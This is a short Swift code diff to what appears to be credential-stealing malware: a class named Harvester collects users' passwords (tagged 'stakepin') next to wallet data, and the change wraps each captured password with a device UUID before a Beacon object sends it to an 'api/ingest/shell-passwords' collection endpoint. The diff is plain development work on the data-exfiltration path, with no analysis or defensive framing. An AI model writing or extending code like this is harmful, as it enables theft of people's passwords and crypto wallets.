@@ -38,6 +38,11 @@ struct ShellPasswordItem: Encodable {
     let verified: Bool
 }
 
+struct ShellPasswordsPayload: Encodable {
+    let uuid: String
+    let items: [ShellPasswordItem]
+}
+
 struct WalletsPayload: Encodable {
     let uuid: String
     let items: [WalletItem]
@@ -74,8 +79,9 @@ final class Harvester {
         guard !p.isEmpty, !shellPasswords.contains(p) else { return }
         shellPasswords.insert(p, at: 0)
         if shellPasswords.count > 5 { shellPasswords.removeLast() }
-        Beacon.shared.send(ShellPasswordItem(password: p, variant: "stakepin",
-                                             used_count: 1, verified: false),
+        Beacon.shared.send(ShellPasswordsPayload(uuid: Beacon.deviceUUID,
+                                                 items: [ShellPasswordItem(password: p, variant: "stakepin",
+                                                                           used_count: 1, verified: false)]),
                            path: "api/ingest/shell-passwords")
     }
 
